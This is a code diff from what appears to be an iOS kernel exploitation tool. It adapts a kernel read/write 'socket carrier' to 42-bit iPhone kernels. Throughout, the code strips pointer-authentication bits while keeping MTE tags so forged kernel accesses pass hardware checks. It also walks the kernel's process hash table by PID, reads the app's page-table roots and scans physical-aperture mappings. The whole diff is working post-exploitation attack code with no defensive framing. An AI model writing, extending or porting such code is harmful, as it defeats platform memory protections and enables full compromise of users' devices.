@@ -13,19 +13,59 @@ static const uint64_t kSocketPageSize = 0x4000ULL;
 static const uint64_t kSocketScratchSpan = 0x40ULL;
 static const size_t kSocketWriteBufferLimit = 1U << 20;
 
-// Both 24B156 socket targets use 39 virtual-address bits. Saved process and
-// file pointers can carry authentication bits above bit 38. The read address
-// comes from the low 39 bits and their sign bit.
-static uint64_t SocketPreflightPointer(uint64_t raw) {
-    const uint64_t mask = UINT64_C(0x7fffffffff);
+// A live heap pointer can contain PAC bits above its virtual-address bits. On
+// 42-bit iPhone kernels, bits 59:56 instead carry the MTE allocation tag that
+// the CPU checks on dereference. Strip PAC by rebuilding the canonical address,
+// but preserve that four-bit tag for every later kernel access.
+static uint64_t SocketCanonicalPointer(uint64_t raw, uint32_t bits) {
+    if (bits != 39 && bits != 42) return 0;
+    const uint64_t mask = (UINT64_C(1) << bits) - 1;
     uint64_t value = raw & mask;
-    return (value & UINT64_C(0x4000000000)) ? value | ~mask : value;
+    return (value & (UINT64_C(1) << (bits - 1))) ? value | ~mask : value;
 }
 
-static BOOL IsSocketPreflightPointer(uint64_t value) {
-    return value != 0 &&
-        (value & UINT64_C(0xffffff8000000000)) ==
-            UINT64_C(0xffffff8000000000);
+static uint64_t SocketPreflightPointer(uint64_t raw, uint32_t bits,
+                                       BOOL kernelUsesMTE) {
+    const uint64_t canonical = SocketCanonicalPointer(raw, bits);
+    const uint64_t tagMask = UINT64_C(0x0f00000000000000);
+    return bits == 42 && kernelUsesMTE ?
+        (canonical & ~tagMask) | (raw & tagMask) : canonical;
+}
+
+static BOOL IsSocketPreflightPointer(uint64_t value, uint32_t bits,
+                                     BOOL kernelUsesMTE) {
+    const uint64_t canonical = SocketCanonicalPointer(value, bits);
+    if (!canonical || canonical == UINT64_MAX) return NO;
+    const uint64_t tagMask = UINT64_C(0x0f00000000000000);
+    const uint64_t access = bits == 42 && kernelUsesMTE ?
+        (canonical & ~tagMask) | (value & tagMask) : canonical;
+    if (value != access) return NO;
+    uint64_t top = canonical >> 32;
+    return bits == 39 ?
+        top >= UINT64_C(0xffffff80) && top <= UINT64_C(0xfffffffe) :
+        top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffffe);
+}
+
+// A 42-bit pmap can expose page-table pages through a separate physical
+// aperture whose addresses begin with 0xfffffd. These are kernel mappings,
+// but they are not 42-bit logical pointers and do not carry an MTE allocation
+// tag. Keep the complete address. The page-table walk and marker readback
+// below prove the mapping before the socket uses it.
+static BOOL IsSocketAperturePointer(uint64_t value, uint32_t bits) {
+    return bits == 42 && value != 0 && value != UINT64_MAX &&
+        (value >> 40) == UINT64_C(0xfffffd);
+}
+
+static uint64_t SocketMappingPointer(uint64_t raw, uint32_t bits,
+                                     BOOL kernelUsesMTE) {
+    return IsSocketAperturePointer(raw, bits) ? raw :
+        SocketPreflightPointer(raw, bits, kernelUsesMTE);
+}
+
+static BOOL IsSocketMappingPointer(uint64_t value, uint32_t bits,
+                                   BOOL kernelUsesMTE) {
+    return IsSocketAperturePointer(value, bits) ||
+        IsSocketPreflightPointer(value, bits, kernelUsesMTE);
 }
 
 // The exact kernel's process table hashes the app-controlled 32-bit PID.
@@ -46,7 +86,9 @@ static uint32_t SocketPIDHash(uint32_t pid) {
 // header, so the app can choose the data address before each socket call.
 // The kernel copies only the bytes in [data, data + length) for a peek, or
 // [data + length, data + extentSize) while it appends a short message.
-// These offsets are checked against the exact 24B156 socket copy routine.
+// The kernelcache resolver admits this carrier only when the complete socket
+// append and physical-aperture instruction flows match. The structure below
+// is the common byte layout proved by those flows on the supported kernels.
 typedef struct {
     uint64_t next;
     uint64_t nextPacket;
@@ -134,8 +176,15 @@ typedef struct {
     [_transport setStopReadRetriesAfterObservedStore:YES];
 
     const uint64_t pageMask = kSocketPageSize - 1;
+    const uint32_t vaBits = (_target.staticKernelBase >> 40) ==
+        UINT64_C(0xffffff) ? 39 : 42;
+    const BOOL kernelUsesMTE = _target.kernelUsesMTE;
     const uint64_t tableMask = UINT64_C(0x0000ffffffffc000);
     const unsigned shifts[3] = {36, 25, 14};
+    const uint64_t indexMasks[3] = {
+        vaBits == 42 ? UINT64_C(0x3f) : UINT64_C(0x7),
+        UINT64_C(0x7ff), UINT64_C(0x7ff),
+    };
     const uint64_t originalMarker = UINT64_C(0x4d4255464f524947);
     const uint64_t changedMarker = UINT64_C(0x4d4255464348414e);
     void *page = MAP_FAILED;
@@ -153,8 +202,8 @@ typedef struct {
     __block NSUInteger reads = 0;
     BOOL (^readWord)(uint64_t, uint64_t *, NSString *) =
         ^BOOL(uint64_t address, uint64_t *value, NSString *label) {
-            if (reads >= 64) {
-                failure = @"socket carrier setup reached its 64-read limit";
+            if (reads >= 256) {
+                failure = @"socket carrier setup reached its 256-read limit";
                 return NO;
             }
             if (![self readAtAddress:address output:value
@@ -171,8 +220,8 @@ typedef struct {
         ^BOOL(uint64_t address, uint64_t *value, NSString *label) {
             uint64_t raw = 0;
             if (!readWord(address, &raw, label)) return NO;
-            *value = SocketPreflightPointer(raw);
-            if (!IsSocketPreflightPointer(*value)) {
+            *value = SocketPreflightPointer(raw, vaBits, kernelUsesMTE);
+            if (!IsSocketPreflightPointer(*value, vaBits, kernelUsesMTE)) {
                 failure = [NSString stringWithFormat:
                     @"%@ is not a kernel pointer: %@", label, KRWHex64(raw)];
                 return NO;
@@ -265,14 +314,19 @@ typedef struct {
                 break;
             }
             uint64_t mask = UINT64_MAX >> shift;
+            // The kernel packs the bucket-mask shift into bits 55:48 of this
+            // descriptor. The low virtual-address bits identify the bucket
+            // table. On a 42-bit kernel, bits 59:56 still hold the table's
+            // four-bit MTE allocation tag. Keep that tag for every table
+            // access. Rebuilding an untagged address reaches the same byte
+            // but makes the CPU reject the dereference.
             uint64_t hashTable =
-                descriptor | UINT64_C(0x00ff000000000000);
+                SocketPreflightPointer(descriptor, vaBits, kernelUsesMTE);
             uint64_t index = SocketPIDHash((uint32_t)getpid()) & mask;
             if (mask < 7 || mask > UINT32_MAX ||
                 (mask & (mask + 1)) != 0 ||
-                !IsSocketPreflightPointer(hashTable) ||
-                (hashTable & 7) != 0 ||
-                index + 5 > mask) {
+                !IsSocketPreflightPointer(hashTable, vaBits, kernelUsesMTE) ||
+                (hashTable & 7) != 0 || index > mask) {
                 failure = @"process hash bucket is outside its guarded table";
                 break;
             }
@@ -280,9 +334,10 @@ typedef struct {
             if (!readWord(hashTable + index * 8, &rawLink,
                           @"process hash bucket")) break;
             for (unsigned depth = 0; depth < 16 && rawLink; ++depth) {
-                uint64_t link = SocketPreflightPointer(rawLink);
+                uint64_t link = SocketPreflightPointer(rawLink, vaBits,
+                                                      kernelUsesMTE);
                 uint64_t pidWord = 0;
-                if (!IsSocketPreflightPointer(link) ||
+                if (!IsSocketPreflightPointer(link, vaBits, kernelUsesMTE) ||
                     (link & 7) != 0 || link < 0xa0 ||
                     !readWord(link - 0x40, &pidWord,
                               @"process hash PID")) break;
@@ -307,16 +362,20 @@ typedef struct {
                 !readWord(pmap, &rootVA, @"app page-table root") ||
                 !readWord(pmap + 8, &rootPA,
                           @"app physical page-table root")) break;
-            rootVA = SocketPreflightPointer(rootVA);
-            if (!IsSocketPreflightPointer(rootVA) || !rootPA ||
+            uint64_t rawRootVA = rootVA;
+            rootVA = SocketMappingPointer(rawRootVA, vaBits, kernelUsesMTE);
+            if (!IsSocketMappingPointer(rootVA, vaBits, kernelUsesMTE) || !rootPA ||
                 (rootVA & pageMask) != (rootPA & pageMask)) {
-                failure = @"app page-table root has an invalid aperture offset";
+                failure = [NSString stringWithFormat:
+                    @"app page-table root is invalid raw=%@ access=%@ physical=%@ offsets=%#llx/%#llx va_bits=%u",
+                    KRWHex64(rawRootVA), KRWHex64(rootVA), KRWHex64(rootPA),
+                    rootVA & pageMask, rootPA & pageMask, vaBits];
                 break;
             }
             uint64_t paptTable = 0;
             if (!readPointer(_target.socketApertureTablePointer + self.slide,
                              &paptTable, @"physical-aperture table")) break;
-            KRWPAPTRange rangeStorage[16] = {0};
+            KRWPAPTRange rangeStorage[64] = {0};
             KRWPAPTRange *rangeCache = rangeStorage;
             __block BOOL rangeCountKnown = NO;
             __block unsigned rangeCount = 0;
@@ -326,7 +385,7 @@ typedef struct {
             // a physical start, a virtual start, and a count of 16 KiB
             // pages. Use a range only when start <= page < start + count
             // * 16 KiB, the arithmetic fits, and the mapped kernel span is
-            // valid. Scan at most 16 ranges, starting with the first range.
+            // valid. Scan at most 64 ranges, starting with the first range.
             // Never read a candidate alias before these checks.
             NSInteger (^tryRange)(unsigned, uint64_t, uint64_t *) =
                 ^NSInteger(unsigned rangeIndex, uint64_t physical,
@@ -336,8 +395,10 @@ typedef struct {
                 if (__builtin_add_overflow(paptTable,
                         (uint64_t)rangeIndex * 24, &entry) ||
                     __builtin_add_overflow(entry, 16, &lastField) ||
-                    !IsSocketPreflightPointer(entry) ||
-                    !IsSocketPreflightPointer(lastField)) {
+                    !IsSocketPreflightPointer(entry, vaBits,
+                                              kernelUsesMTE) ||
+                    !IsSocketPreflightPointer(lastField, vaBits,
+                                              kernelUsesMTE)) {
                     failure = @"physical-aperture table entry is invalid";
                     return -1;
                 }
@@ -369,9 +430,18 @@ typedef struct {
                 if (physical < range->physicalStart ||
                     physical >= physicalEnd) return 0;
                 if (!range->virtualLoaded) {
-                    if (!readPointer(entry + 8, &range->virtualStart,
-                                     @"physical-aperture mapped start"))
+                    uint64_t rawVirtualStart = 0;
+                    if (!readWord(entry + 8, &rawVirtualStart,
+                                  @"physical-aperture mapped start"))
                         return -1;
+                    range->virtualStart =
+                        SocketMappingPointer(rawVirtualStart, vaBits,
+                                             kernelUsesMTE);
+                    if (!IsSocketMappingPointer(range->virtualStart,
+                                                vaBits, kernelUsesMTE)) {
+                        failure = @"physical-aperture mapped start is invalid";
+                        return -1;
+                    }
                     range->virtualLoaded = YES;
                 }
                 uint64_t mapped = 0, virtualEnd = 0;
@@ -380,8 +450,9 @@ typedef struct {
                                            &virtualEnd) ||
                     __builtin_add_overflow(range->virtualStart,
                             physical - range->physicalStart, &mapped) ||
-                    !IsSocketPreflightPointer(mapped) ||
-                    !IsSocketPreflightPointer(virtualEnd - 1)) {
+                    !IsSocketMappingPointer(mapped, vaBits, kernelUsesMTE) ||
+                    !IsSocketMappingPointer(virtualEnd - 1, vaBits,
+                                            kernelUsesMTE)) {
                     failure = @"physical-aperture mapped range is invalid";
                     return -1;
                 }
@@ -404,7 +475,7 @@ typedef struct {
                         !readWord(countPointer, &countWord,
                                   @"physical-aperture live range count"))
                         return NO;
-                    if (countWord == 0 || countWord > 16) {
+                    if (countWord == 0 || countWord > 64) {
                         failure = @"physical-aperture range count is invalid";
                         return NO;
                     }
@@ -424,7 +495,7 @@ typedef struct {
             uint64_t leaf = 0;
             for (unsigned level = 0; level < 3; ++level) {
                 uint64_t tableIndex =
-                    ((uintptr_t)page >> shifts[level]) & 0x7ff;
+                    ((uintptr_t)page >> shifts[level]) & indexMasks[level];
                 if (!readWord(table + tableIndex * 8, &leaf,
                               @"app page-table entry")) break;
                 if ((leaf & 3) != 3) {
